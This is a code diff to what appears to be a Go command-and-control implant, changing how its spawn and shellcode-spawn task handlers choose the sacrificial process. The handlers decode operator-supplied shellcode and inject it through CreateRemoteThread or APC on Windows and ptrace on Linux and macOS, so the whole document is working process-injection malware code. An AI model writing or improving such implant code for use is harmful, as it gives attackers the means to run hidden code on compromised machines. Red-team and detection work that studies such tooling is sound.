@@ -64,7 +64,11 @@ func handleInjectMethods(task Task, res *TaskResult) {
 
 func handleSpawn(task Task, res *TaskResult) {
 	parts := strings.SplitN(task.Command, "|", 3)
-	targetExe := "rundll32.exe"
+	// No operator target leaves targetExe empty on purpose: spawnProcess then
+	// applies the session's spawnto before its own platform default, which is
+	// the whole point of `set_spawnto`. Pre-filling a default here would make
+	// the session value unreachable.
+	targetExe := ""
 	technique := "CreateRemoteThread"
 	if len(parts) > 0 && parts[0] != "" {
 		targetExe = parts[0]
@@ -116,20 +120,15 @@ func handleShinject(task Task, res *TaskResult) {
 }
 
 func handleShspawn(task Task, res *TaskResult) {
-	targetExe := ""
+	// As with spawn: the operator's target wins, then the session spawnto, then
+	// spawnProcess's platform default. Only the technique is OS-specific here.
+	targetExe := task.Command
 	tech := ""
-	if runtime.GOOS == "windows" {
-		targetExe = "rundll32.exe"
+	switch runtime.GOOS {
+	case "windows":
 		tech = "apc"
-	} else if runtime.GOOS == "linux" {
-		targetExe = "/bin/sleep"
+	case "linux", "darwin":
 		tech = "ptrace"
-	} else if runtime.GOOS == "darwin" {
-		targetExe = "/usr/bin/yes"
-		tech = "ptrace"
-	}
-	if task.Command != "" {
-		targetExe = task.Command
 	}
 	shellcode, _ := base64.StdEncoding.DecodeString(task.Data)
 	if len(shellcode) == 0 {
